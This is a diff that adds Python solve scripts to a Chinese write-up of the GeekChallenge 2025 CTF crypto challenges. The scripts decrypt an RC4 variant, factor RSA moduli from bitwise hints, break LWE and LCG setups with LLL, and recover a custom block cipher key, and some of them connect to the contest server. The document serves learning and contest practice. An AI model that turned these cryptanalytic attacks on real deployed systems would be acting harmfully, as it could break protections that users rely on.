+        j = (j + S[i] + key[i % len(key)]) % 256
+        S[i], S[j] = S[j], S[i]
+
+    i = j = 0
+    out = []
+    for byte in data:
+        i = (i + 1) % 256
+        j = (j + S[i]) % 256
+        S[i], S[j] = S[j], S[i]
+        k = S[(S[i] + S[j]) % 256]
+        out.append((byte - k) % 256)  # 减法解密
+    return bytes(out)
+
+
+cipher_bytes = [
+    0xB4, 0xCD, 0x69, 0x54, 0xBD, 0x67, 0x20, 0x9D, 0xF2, 0xC3, 0x24, 0x14, 0xC2, 0x1B, 0xE9, 0x6A,
+    0x44, 0x14, 0x4E, 0x39, 0xC5, 0xC8, 0x5B, 0x11, 0x75, 0xAD, 0xDE, 0xBB, 0xFE, 0xE4, 0x6E, 0x65,
+    0x06, 0x9A, 0x91, 0xFE, 0xA0, 0x68, 0xA4, 0x86, 0x17, 0x6C, 0x0A, 0xCF, 0x1E, 0x67, 0xE3, 0x0D,
+    0x60, 0x47, 0x13, 0x6B, 0xD1, 0x36, 0xF2, 0x77, 0x58, 0x76, 0x1E, 0x98, 0xF5, 0x7F, 0x0A, 0x92,
+    0xB7, 0x0A, 0xEA, 0xAE, 0x46, 0x7E, 0x6A, 0x18, 0x4A, 0x59, 0x4E, 0x71, 0xB2, 0xE1, 0x41, 0x7A,
+    0x0B, 0x31, 0xBA, 0xC6, 0xAA, 0xCF, 0xCE, 0x09, 0xBF, 0x2E, 0xF8, 0x4D, 0x75, 0xEF, 0x14, 0xED,
+    0x5F, 0x66, 0x44, 0x6F, 0xDE, 0xE2, 0x7C, 0x10, 0x8C, 0xB7, 0x4E, 0x6B, 0xB2, 0xD4, 0xF6, 0x91,
+    0xD7, 0x84, 0x86, 0x1F, 0xF8, 0x65, 0x94, 0x0B, 0x14, 0x28, 0xFB, 0xDD, 0x47, 0xF4, 0xC1, 0x17,
+    0x42, 0x3F, 0x1E, 0x38, 0x07, 0xBB, 0x37, 0x33, 0x12, 0x0C, 0x16, 0x68, 0xE0, 0x23, 0x12, 0x75,
+    0x72, 0xD9, 0x71, 0x7A, 0x88, 0xD0, 0x46, 0x28, 0x88, 0xAD, 0x1E, 0x98, 0x8F, 0x92, 0x7E, 0x0E,
+    0x69, 0x29, 0x37, 0xB1, 0xFF, 0xC5, 0xAF, 0x6F, 0x41, 0x37, 0x65, 0x0E, 0xD2, 0x62, 0x11, 0x8F,
+    0xA6, 0x3E, 0x95, 0xF5, 0x80, 0x9A, 0xDC,
+]
+key = b'Samsara'
+plain = rc4_variant_decrypt(key, cipher_bytes)
+print(plain)
+```
+
+<details class="wp-source-screenshot">
+<summary>查看原始截图</summary>
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image105.png" alt="GeekChallenge 原稿截图 107">
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image109.png" alt="GeekChallenge 原稿截图 111">
+</details>
+
+很快发现密文是![GeekChallenge 原稿截图 108](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image106.png)cipher，打开并且喂给ai提取出来就是了
 
 密钥是53 61 6D 73 61 72 61
 
@@ -724,7 +1360,8 @@ Samsara：没救了烧了吧**
 
 ![GeekChallenge 原稿截图 109](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image107.png)![GeekChallenge 原稿截图 110](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image108.png)
 
-![GeekChallenge 原稿截图 111](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image109.png)![GeekChallenge 原稿截图 112](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image110.png)AI识别出是RC4，但是最后一步改了一点
+
+![GeekChallenge 原稿截图 112](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image110.png)AI识别出是RC4，但是最后一步改了一点
 
 于是得到了这段让我泪崩的flag，真心感谢Samsara：
 
@@ -798,11 +1435,144 @@ $${\mathbf{A = p}\mathbf{\&}\mathbf{q}
 
 > 如果 $\mathbf{A}_{\mathbf{i}}\mathbf{= 1}$：$\mathbf{p}_{\mathbf{i}}\mathbf{= 1}$，$\mathbf{q}_{\mathbf{i}}\mathbf{= 1}$
 >
-> ![GeekChallenge 原稿截图 113](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image111.png)如果 $\mathbf{A}_{\mathbf{i}}\mathbf{= 0}$：$\mathbf{p}_{\mathbf{i}}$ 和 $\mathbf{q}_{\mathbf{i}}$ 至少一个为 0
+>
 
-![GeekChallenge 原稿截图 114](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image112.png)![GeekChallenge 原稿截图 115](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image113.png)
+```python
+from pwn import remote, context
+import argparse
+import re
 
-![GeekChallenge 原稿截图 116](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image114.png)![GeekChallenge 原稿截图 117](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image115.png)
+context.log_level = 'info'
+
+
+def recover_p_from_xor_bt(n, s, bits=None, max_keep=2000):
+    if bits is None:
+        bits = max(n.bit_length(), s.bit_length())
+    candidates = {0}
+    for k in range(bits):
+        mask = (1 << (k + 1)) - 1
+        new_cands = set()
+        for cand in candidates:
+            for b in (0, 1):
+                candidate = cand | (b << k)
+                q_candidate = candidate ^ s
+                if ((candidate * q_candidate) & mask) == (n & mask):
+                    new_cands.add(candidate)
+        if not new_cands:
+            raise ValueError(f'No candidates at bit {k}.')
+        if len(new_cands) > max_keep:
+            new_cands = set(sorted(new_cands)[:max_keep])
+        candidates = new_cands
+    sols = [cand for cand in candidates if cand != 0 and n % cand == 0]
+    return sols, candidates
+
+
+number_re = re.compile(r'\b\d{5,}\b')
+
+
+def extract_bigints(text):
+    found = number_re.findall(text)
+    return [int(x) for x in found]
+
+
+def correct_and_attack(n, a_and, r, hint, max_keep=10000):
+    bits = 512
+    candidates = {(0, 0)}
+    for k in range(bits):
+        mask = (1 << (k + 1)) - 1
+        new_cands = set()
+        bit_a = (a_and >> k) & 1
+        bit_r = (r >> k) & 1
+        bit_h = (hint >> k) & 1
+        for p_part, q_part in candidates:
+            for p_bit in (0, 1):
+                for q_bit in (0, 1):
+                    if bit_a == 1:
+                        if not (p_bit == 1 and q_bit == 1):
+                            continue
+                    else:
+                        if p_bit == 1 and q_bit == 1:
+                            continue
+                    if bit_r == 1:
+                        if p_bit != bit_h:
+                            continue
+                    p_new = p_part | (p_bit << k)
+                    q_new = q_part | (q_bit << k)
+                    if ((p_new * q_new) & mask) == (n & mask):
+                        new_cands.add((p_new, q_new))
+        if len(new_cands) > max_keep:
+            new_cands = set(sorted(new_cands, key=lambda x: x[0])[:max_keep])
+        candidates = new_cands
+        if k % 50 == 0:
+            print(f'[*] 处理到第 {k} 位，候选数: {len(candidates)}')
+
+    solutions = []
+    for p, q in candidates:
+        if p > 0 and q > 0 and p * q == n:
+            if (p & q) == a_and and (r & p) == hint:
+                solutions.append((p, q))
+    return solutions
+
+
+def exploit(host, port):
+    io = remote(host, port)
+    welcome1 = io.recvline().decode()
+    print('[服务器]', welcome1.strip())
+    io.sendline(b'hello')
+    welcome2 = io.recvline().decode()
+    print('[服务器]', welcome2.strip())
+
+    data1 = io.recvuntil(b'gift1=').decode() + io.recvline().decode()
+    nums1 = extract_bigints(data1)
+    n1, gift1 = nums1[0], nums1[1]
+    print(f'[第一关] n1位数: {n1.bit_length()}, gift1位数: {gift1.bit_length()}')
+    print('[*] 解第一关...')
+    sols1, _ = recover_p_from_xor_bt(n1, gift1, max_keep=5000)
+    if not sols1:
+        print('[-] 第一关无解！')
+        return
+    p1 = sols1[0]
+    print('[+] 找到 p1')
+    io.sendline(str(p1).encode())
+    resp = io.recvline().decode()
+    print('[服务器]', resp.strip())
+
+    data2 = io.recvuntil(b'r=').decode() + io.recvline().decode()
+    nums2 = extract_bigints(data2)
+    n2, gift2, hint, r = nums2[0], nums2[1], nums2[2], nums2[3]
+    print(f'[第二关] n2位数: {n2.bit_length()}')
+    print(f'[第二关] gift2位数: {gift2.bit_length()}')
+    print(f'[第二关] hint位数: {hint.bit_length()}')
+    print(f'[第二关] r位数: {r.bit_length()}')
+    print('[*] 解第二关...')
+    sols2 = correct_and_attack(n2, gift2, r, hint, max_keep=20000)
+    p2 = sols2[0][0]
+    print('[+] 找到 p2')
+    io.sendline(str(p2).encode())
+    flag_msg = io.recvall(timeout=2).decode()
+    print('[最终结果]', flag_msg)
+    io.close()
+
+
+if __name__ == '__main__':
+    parser = argparse.ArgumentParser()
+    parser.add_argument('host', nargs='?', default='geek.ctfplus.cn')
+    parser.add_argument('port', nargs='?', type=int, default=32314)
+    args = parser.parse_args()
+    exploit(args.host, args.port)
+```
+
+<details class="wp-source-screenshot">
+<summary>查看原始截图</summary>
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image111.png" alt="GeekChallenge 原稿截图 113">
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image112.png" alt="GeekChallenge 原稿截图 114">
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image113.png" alt="GeekChallenge 原稿截图 115">
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image114.png" alt="GeekChallenge 原稿截图 116">
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image115.png" alt="GeekChallenge 原稿截图 117">
+</details>
+
+如果 $\mathbf{A}_{\mathbf{i}}\mathbf{= 0}$：$\mathbf{p}_{\mathbf{i}}$ 和 $\mathbf{q}_{\mathbf{i}}$ 至少一个为 0
+
 
 ``` text
 SYC{hahaha_th1_factor_is_N0t_ha16}
@@ -824,7 +1594,43 @@ SYC{hahaha_th1_factor_is_N0t_ha16}
 SYC{y0u_sh0u1d_learn_a_l0t_a0bout_LLL}
 ```
 
-![GeekChallenge 原稿截图 121](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image119.png)
+
+原图的 `n`、`c_inner` 和 `p_m` 长整数在右侧被截断，需要从题目数据补齐。
+
+```python
+from Crypto.Util.number import *
+from math import floor
+
+n = ...
+c_inner = ...
+inner = 44972
+e = 65537
+p_m = ...
+
+for m in range(0, 256):
+    p = p_m + m
+    if isPrime(p):
+        if n % p == 0:
+            q = n // p
+            if isPrime(q):
+                print('[+] Found p, q')
+                print('p =', p)
+                print('q =', q)
+                break
+
+phi = (p - 1) * (q - 1)
+d = inverse(e, phi)
+c = c_inner + inner
+m_flag = pow(c, d, n)
+flag = long_to_bytes(m_flag)
+print('\n[+] FLAG =', flag.decode())
+```
+
+<details class="wp-source-screenshot">
+<summary>查看原始截图</summary>
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image119.png" alt="GeekChallenge 原稿截图 121">
+</details>
+
 
 #### ez_lwe
 
@@ -832,13 +1638,93 @@ SYC{y0u_sh0u1d_learn_a_l0t_a0bout_LLL}
 
 ![GeekChallenge 原稿截图 122](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image120.png)![GeekChallenge 原稿截图 123](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image121.png)**附件:lwe.py**
 
-![GeekChallenge 原稿截图 124](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image122.png)![GeekChallenge 原稿截图 125](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image123.png)
+
+截图中的 `b_val`、`A_val` 和 `CC` 数据横向截断，下列位置需填入题目完整数据。代码使用 Python 调用 SageMath。
+
+```python
+from sage.all import *
+from Crypto.Util.number import long_to_bytes
+
+b_val = ...
+A_val = ...
+p = 15444306518755915379
+CC = ...
+n, m = 48, 60
+L_bound, R_bound = 5900, 6000
+avg_shift = (L_bound + R_bound) // 2
+
+b_vec = vector(ZZ, b_val)
+b_shifted = vector(ZZ, [(x - avg_shift) for x in b_val])
+A_mat_gp = matrix(GF(p), A_val)
+A_mat_ZZ = matrix(ZZ, m, n)
+for r in range(m):
+    for c in range(n):
+        A_mat_ZZ[r, c] = int(A_val[r][c])
+
+latt = matrix(ZZ, m + n + 1, m + 1)
+for i in range(m):
+    latt[i, i] = p
+for i in range(n):
+    for j in range(m):
+        latt[m + i, j] = A_mat_ZZ[j, i]
+for i in range(m):
+    latt[m + n, i] = -b_shifted[i]
+latt[m + n, m] = 1
+
+print('开始 LLL 规约...')
+reduced_basis = latt.LLL()
+print('LLL 完成。寻找解...')
+s_recovered = None
+for row in reduced_basis:
+    last_val = row[m]
+    if abs(last_val) == 1:
+        sign = last_val
+        possible_e_centered = [-sign * x for x in row[:m]]
+        possible_e = [x + avg_shift for x in possible_e_centered]
+        is_valid = True
+        for err in possible_e:
+            if not (L_bound <= err <= R_bound):
+                is_valid = False
+                break
+        if is_valid:
+            print('找到合法的误差向量 e！')
+            e_vec = vector(GF(p), possible_e)
+            target_b = vector(GF(p), b_val) - e_vec
+            try:
+                s_recovered = A_mat_gp.solve_right(target_b)
+                break
+            except ValueError:
+                continue
+
+if s_recovered:
+    print('成功恢复 s！')
+    S = [int(x) for x in s_recovered]
+    Key = 1
+    for i in range(10):
+        Key *= S[i]
+    M_int = int(CC) ^ int(Key)
+    try:
+        flag = long_to_bytes(M_int)
+        print('Flag:', flag)
+    except Exception as e:
+        print('解码 Flag 失败，可能是 Key 计算错误或 S 恢复错误。', e)
+        print('M_int:', M_int)
+else:
+    print('未找到解。')
+```
+
+<details class="wp-source-screenshot">
+<summary>查看原始截图</summary>
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image122.png" alt="GeekChallenge 原稿截图 124">
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image123.png" alt="GeekChallenge 原稿截图 125">
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image124.png" alt="GeekChallenge 原稿截图 126">
+</details>
+
 
 ``` text
 SYC{fuck_It_to0_n0s1y_I_wanna_to_slee_121p1p_s1hit1}
 ```
 
-![GeekChallenge 原稿截图 126](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image124.png)
 
 **批评一下，flag怎么还骂人呢**
 
@@ -926,13 +1812,152 @@ $$\mathbf{seed}^{\mathbf{4}}\mathbf{\equiv n \times}\mathbf{a}^{\mathbf{- (24 + 
 
 $$\mathbf{x}_{\mathbf{n + 1}}\mathbf{\  \equiv \ }\mathbf{x}_{\mathbf{n}}\mathbf{- \ f(}\mathbf{x}_{\mathbf{n}}\mathbf{)/f'(}\mathbf{x}_{\mathbf{n}}\mathbf{)\  \equiv \ (}\mathbf{x}_{\mathbf{n}}\mathbf{\  + \ a/}\mathbf{x}_{\mathbf{n}}\mathbf{)/}2\mathbf{\ (mod\ }pᵏ⁺¹\mathbf{)}$$
 
-![GeekChallenge 原稿截图 127](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image125.png)再进行正向验证是否得到$\mathbf{n}$
 
-![GeekChallenge 原稿截图 128](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image126.png)
+原图的 `n`、`c`、`a` 在右侧被截断，需从题目数据补齐。
 
-![GeekChallenge 原稿截图 129](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image127.png)
+```python
+from Crypto.Util.number import *
+import gmpy2
 
-![GeekChallenge 原稿截图 130](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image128.png)
+n = ...
+e = 65537
+c = ...
+a = ...
+
+
+class Function:
+    def __init__(self, seed, a, m):
+        self.seed = seed
+        self.a = a
+        self.m = m
+
+    def generate(self):
+        self.seed = (self.a * self.seed) % self.m
+        return self.seed
+
+
+def solve_sqrt_mod_2k(val, k):
+    val = int(val)
+    k = int(k)
+    if val % 2 == 0:
+        return []
+    if val % 8 != 1:
+        return []
+    x = 1
+    modulus = 1 << k
+    mask = modulus - 1
+    for _ in range(10):
+        try:
+            inv_x = pow(x, -1, modulus)
+        except:
+            return []
+        step = x + val * inv_x
+        x = step // 2
+        x &= mask
+    roots = set()
+    m = modulus
+    r1 = x
+    r2 = (m - x) % m
+    r3 = (x + m//2) % m
+    r4 = (m - x + m//2) % m
+    roots.update([r1, r2, r3, r4])
+    return list(roots)
+
+
+def is_prime(n, k=10):
+    return gmpy2.is_prime(n, k)
+
+
+def nbits(n):
+    return n.bit_length()
+
+
+def check_candidate(seed_candidate, e, n, c, a):
+    """检查候选 seed 是否正确"""
+    func = Function(seed_candidate, a, 1 << 256)
+    primes = []
+    limit_attempts = 20000
+    count = 0
+    while len(primes) < 4:
+        p = 0
+        for i in range(4):
+            p <<= 256
+            p |= func.generate()
+        count += 1
+        if count > limit_attempts:
+            return False
+        if nbits(p) != 1024:
+            continue
+        if not is_prime(p):
+            continue
+        primes.append(p)
+
+    product = 1
+    for p in primes:
+        product *= p
+    if product == n:
+        print(f'\n[+] Seed found: {seed_candidate}')
+        print(f'[+] Primes: {primes}')
+        phi = 1
+        for p in primes:
+            phi *= (p - 1)
+        d = pow(e, -1, phi)
+        m_int = pow(c, d, n)
+        try:
+            flag = long_to_bytes(m_int)
+            print(f'[+] Flag: {flag.decode()}')
+            return True
+        except Exception as e:
+            print(f'[+] Decrypted m (int): {m_int}')
+            print(f'[!] Decode error: {e}')
+            return True
+    return False
+
+
+def solve():
+    print('[*] Start searching for seed (Range: 0 - 100000)...')
+    m_mod = 1 << 256
+    try:
+        a_inv = pow(a, -1, m_mod)
+    except:
+        print("[-] Error: 'a' is not invertible.")
+        return
+    a_inv_4 = pow(a_inv, 4, m_mod)
+    current_rhs = n % m_mod
+    roots_found_count = 0
+    for K in range(100001):
+        ys = solve_sqrt_mod_2k(current_rhs, 256)
+        for y in ys:
+            ss = solve_sqrt_mod_2k(y, 256)
+            for s in ss:
+                roots_found_count += 1
+                if roots_found_count % 5000 == 0:
+                    print(f'[Debug] Found {roots_found_count} math roots (last at K={K})...')
+                if nbits(s) == 256 and is_prime(s):
+                    print(f'[!] Candidate prime seed found at K={K}: {s}')
+                    if check_candidate(s, e, n, c, a):
+                        print('[+] Success!')
+                        return
+        current_rhs = (current_rhs * a_inv_4) % m_mod
+        if K % 2000 == 0 and K > 0:
+            print(f'[*] Checked K = {K}')
+    print('[-] Seed not found in the given range.')
+
+
+if __name__ == '__main__':
+    solve()
+```
+
+<details class="wp-source-screenshot">
+<summary>查看原始截图</summary>
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image125.png" alt="GeekChallenge 原稿截图 127">
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image126.png" alt="GeekChallenge 原稿截图 128">
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image127.png" alt="GeekChallenge 原稿截图 129">
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image128.png" alt="GeekChallenge 原稿截图 130">
+</details>
+
+再进行正向验证是否得到$\mathbf{n}$
+
 
 ``` text
 SYC{ras3_t0_h1gh3r_power5}
@@ -948,13 +1973,92 @@ SYC{ras3_t0_h1gh3r_power5}
 
 ![GeekChallenge 原稿截图 131](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image129.png)![GeekChallenge 原稿截图 132](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image130.png)![GeekChallenge 原稿截图 133](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image131.png)
 
-![GeekChallenge 原稿截图 134](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image132.png)![GeekChallenge 原稿截图 135](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image133.png)
+
+以下是原稿在 SageMath 环境中的脚本主体；先填入 `data.txt` 的题目参数。
+
+```python
+from Crypto.Util.number import long_to_bytes, inverse
+
+# 在已载入 SageMath 的环境中运行，并填入 data.txt 中的参数。
+
+
+def solve():
+    print('[-] Step 1: Recovering m1...')
+    q = 0x10001
+    p_lwe = 257
+    V = VectorSpace(GF(q), 64)
+    S_vec = V(S)
+    A_vec = V(A)
+    dot_val = A_vec * S_vec
+    diff = (b - int(dot_val)) % q
+    if diff > q // 2:
+        diff -= q
+    m1 = diff % p_lwe
+    print(f'[+] Recovered m1: {m1}')
+
+    print('[-] Step 2: Recovering s[4] using Lattice...')
+    mat = Matrix(ZZ, [[1, h_key], [0, p_key]])
+    target = vector(ZZ, [0, c_key])
+    M_weight = p_key
+    L_svp = Matrix(ZZ, [
+        [1, h_key, 0],
+        [0, p_key, 0],
+        [0, -c_key, M_weight],
+    ])
+    reduced_L = L_svp.LLL()
+    s4 = None
+    for row in reduced_L:
+        if abs(row[2]) == M_weight:
+            potential_s4 = -row[1]
+            if potential_s4 < 0:
+                potential_s4 = -potential_s4
+                pass
+            s4_cand = abs(row[1])
+            if s4_cand < p_key:
+                s4 = s4_cand
+                break
+    if s4 is None:
+        print('[!] Failed to recover s[4]')
+        return
+    print(f'[+] Recovered s[4]: {s4}')
+
+    print('[-] Step 3: Breaking LCG...')
+    s5 = s5_enc + m1
+    states = [s1, s2, s3, s4, s5]
+    diffs = [states[i+1] - states[i] for i in range(4)]
+    val1 = diffs[1]**2 - diffs[0]*diffs[2]
+    val2 = diffs[2]**2 - diffs[1]*diffs[3]
+    n = gcd(val1, val2)
+    while n > 1 and not is_prime(n):
+        break
+    print(f'[+] Recovered n: {n}')
+
+    t0 = states[1] - states[0]
+    t1 = states[2] - states[1]
+    a = (t1 * inverse(t0, n)) % n
+    b = (states[1] - a * states[0]) % n
+    print(f'[+] Recovered a: {a}')
+    print(f'[+] Recovered b: {b}')
+    m_rec = ((states[0] - b) * inverse(a, n)) % n
+    flag = long_to_bytes(m_rec)
+    print(f'\n[*] Flag: {flag}')
+
+
+solve()
+```
+
+<details class="wp-source-screenshot">
+<summary>查看原始截图</summary>
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image132.png" alt="GeekChallenge 原稿截图 134">
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image133.png" alt="GeekChallenge 原稿截图 135">
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image134.png" alt="GeekChallenge 原稿截图 136">
+</details>
+
 
 ``` text
 SYC{when_meet_LLL_W1th_Lc0}
 ```
 
-![GeekChallenge 原稿截图 136](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image134.png)
 
 ### Week 4
 
@@ -980,11 +2084,156 @@ $$C' = S\left( M \oplus K_{1} \right) \oplus K_{2}$$
 
 $$C_{i}' = S(M_{i} \oplus K_{1,i}) \oplus K_{2,i}'$$
 
-![GeekChallenge 原稿截图 137](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image135.png)![GeekChallenge 原稿截图 138](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image136.png)
 
-![GeekChallenge 原稿截图 139](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image137.png)![GeekChallenge 原稿截图 140](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image138.png)
+```python
+from pwn import *
+from Crypto.Cipher import AES
+from Crypto.Util.Padding import unpad
+from Crypto.Util.number import long_to_bytes
+import ast
 
-![GeekChallenge 原稿截图 141](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image139.png)![GeekChallenge 原稿截图 142](/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image140.png)
+HOST = 'geek.ctfplus.cn'
+PORT = 32735
+P = [10, 21, 40, 84, 41, 11, 60, 110, 83, 17, 36, 125, 112, 4, 19, 64, 53, 34, 73, 113,
+     108, 57, 103, 8, 12, 58, 27, 117, 51, 126, 47, 111, 14, 99, 116, 25, 30, 1, 37,
+     54, 67, 44, 88, 96, 76, 123, 7, 22, 65, 20, 118, 94, 95, 18, 50, 6, 61, 102, 49,
+     86, 38, 62, 9, 43, 71, 127, 32, 104, 100, 59, 29, 0, 79, 31, 89, 105, 121, 39,
+     75, 91, 114, 2, 81, 28, 97, 106, 3, 24, 87, 80, 93, 120, 66, 5, 72, 101, 23, 56,
+     92, 98, 119, 78, 63, 124, 15, 42, 16, 35, 115, 122, 90, 52, 82, 46, 48, 107, 70,
+     69, 33, 55, 45, 26, 74, 109, 13, 85, 77, 68]
+S_BOX = [186, 99, 226, 183, 75, 20, 152, 193, 4, 205, 38, 2, 9, 189, 3, 19, 89, 28, 228,
+         44, 225, 12, 0, 142, 30, 59, 54, 247, 138, 60, 137, 211, 153, 70, 109, 101,
+         130, 27, 252, 234, 77, 241, 132, 49, 46, 190, 214, 115, 184, 122, 199, 76,
+         103, 111, 182, 240, 31, 166, 48, 85, 11, 114, 171, 78, 230, 80, 15, 93, 239,
+         191, 176, 249, 179, 244, 45, 150, 125, 106, 1, 55, 50, 42, 26, 82, 33, 235,
+         135, 91, 22, 217, 128, 127, 254, 216, 221, 156, 104, 36, 229, 79, 227, 117,
+         136, 215, 72, 24, 202, 200, 147, 43, 158, 223, 236, 92, 112, 175, 35, 168,
+         96, 98, 248, 110, 58, 160, 218, 102, 74, 40, 208, 165, 159, 172, 123, 155,
+         178, 149, 177, 34, 154, 198, 185, 88, 64, 170, 207, 139, 162, 140, 144, 90,
+         194, 169, 6, 108, 237, 203, 81, 95, 201, 68, 16, 107, 174, 94, 105, 173, 157,
+         246, 148, 163, 220, 126, 23, 253, 164, 65, 143, 52, 181, 51, 84, 197, 21, 187,
+         113, 224, 63, 195, 32, 53, 151, 243, 250, 73, 120, 39, 134, 251, 188, 233, 87,
+         56, 118, 222, 161, 10, 133, 141, 232, 69, 238, 145, 29, 119, 57, 196, 14, 242,
+         131, 167, 37, 13, 255, 71, 83, 209, 100, 219, 245, 210, 66, 129, 204, 146, 86,
+         17, 212, 192, 231, 47, 206, 62, 61, 67, 18, 124, 8, 41, 97, 116, 25, 5, 7, 213,
+         121, 180]
+
+
+def int_to_bin_128bit(T):
+    return format(T, '0128b')
+
+
+def bin_to_int_128bit(b):
+    return int(b, 2)
+
+
+def generate_inv_P(P):
+    INP = [0] * 128
+    for i in range(128):
+        INP[P[i] % 128] = i
+    return INP
+
+
+INP = generate_inv_P(P)
+
+
+def P_inv_ex(T):
+    bin_T = int_to_bin_128bit(T)
+    permuted_bin = ['0'] * 128
+    for i in range(128):
+        permuted_bin[i] = bin_T[INP[i] % 128]
+    permuted_int = bin_to_int_128bit(''.join(permuted_bin))
+    return permuted_int
+
+
+def int_to_byte_array_le(n):
+    return [(n >> (8 * i)) & 0xFF for i in range(16)]
+
+
+def solve():
+    context.log_level = 'info'
+    io = remote(HOST, PORT)
+    io.recvuntil(b'Cipher=')
+    cipher_line = io.recvline().strip()
+    cipher_bytes = ast.literal_eval(cipher_line.decode())
+    io.recvuntil(b'IV=')
+    iv_line = io.recvline().strip()
+    iv_bytes = ast.literal_eval(iv_line.decode())
+    log.info(f'Cipher: {cipher_bytes.hex()}')
+    log.info(f'IV: {iv_bytes.hex()}')
+
+    payloads = []
+    for i in range(32):
+        payloads.append(bytes([33 + i] * 16))
+    data_pairs = []
+    log.info('Collecting data pairs...')
+    for m_bytes in payloads:
+        io.recvuntil(b'please Input M')
+        io.sendline(m_bytes)
+        io.recvuntil(b'M=')
+        io.recvline()
+        io.recvuntil(b'C=')
+        c_line = io.recvline().strip()
+        c_int = int(c_line)
+        data_pairs.append((m_bytes, c_int))
+    io.close()
+
+    log.info('Recovering Key1...')
+    recovered_key_bytes = [0] * 16
+    for byte_idx in range(16):
+        candidates = []
+        for k_cand in range(256):
+            valid = True
+            m0 = data_pairs[0][0]
+            c0 = data_pairs[0][1]
+            c0_prime = P_inv_ex(c0)
+            c0_prime_bytes = int_to_byte_array_le(c0_prime)
+            expected_k2_prime = S_BOX[m0[byte_idx] ^ k_cand] ^ c0_prime_bytes[byte_idx]
+            for m, c in data_pairs[1:]:
+                c_prime = P_inv_ex(c)
+                c_prime_bytes = int_to_byte_array_le(c_prime)
+                calc_k2_prime = S_BOX[m[byte_idx] ^ k_cand] ^ c_prime_bytes[byte_idx]
+                if calc_k2_prime != expected_k2_prime:
+                    valid = False
+                    break
+            if valid:
+                candidates.append(k_cand)
+        if len(candidates) == 1:
+            recovered_key_bytes[byte_idx] = candidates[0]
+        else:
+            log.error(f'Failed to uniquely identify byte {byte_idx}. Candidates: {candidates}')
+            return
+
+    key_int = 0
+    for i in range(16):
+        key_int |= (recovered_key_bytes[i] << (8 * i))
+    key_bytes = long_to_bytes(key_int)
+    log.info(f'Recovered Key1 (int): {key_int}')
+    log.info(f'Recovered Key1 (bytes): {key_bytes.hex()}')
+    try:
+        cipher = AES.new(key_bytes, AES.MODE_CBC, iv_bytes)
+        plaintext = unpad(cipher.decrypt(cipher_bytes), AES.block_size)
+        log.success(f'Flag: {plaintext.decode()}')
+    except Exception as e:
+        log.error(f'Decryption failed: {e}')
+
+
+if __name__ == '__main__':
+    solve()
+```
+
+<details class="wp-source-screenshot">
+<summary>查看原始截图</summary>
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image135.png" alt="GeekChallenge 原稿截图 137">
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image136.png" alt="GeekChallenge 原稿截图 138">
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image137.png" alt="GeekChallenge 原稿截图 139">
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image138.png" alt="GeekChallenge 原稿截图 140">
+<img src="/images/wp-drafts/GeekChallenge2025-wp-Cha-god-molmol/image140.png" alt="GeekChallenge 原稿截图 142">
+</details>
+
+
